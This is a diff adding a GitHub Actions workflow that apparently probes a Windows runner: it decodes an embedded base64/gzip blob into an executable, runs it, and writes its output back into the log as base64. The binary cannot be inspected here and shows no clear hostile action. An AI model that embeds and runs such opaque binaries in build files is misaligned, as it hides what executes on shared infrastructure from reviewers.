@@ -1,0 +1,47 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: winorder
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > winorder.exe
+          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
+          b2zlapEAEAAA
+          B64
+          set +e
+          timeout 60 ./winorder.exe < /dev/null > winorder.txt
+          echo "exit=$?"
+          sha256sum winorder.txt
+          echo BEGIN-winorder
+          gzip -9c winorder.txt | base64 -w 4000
+          echo END-winorder
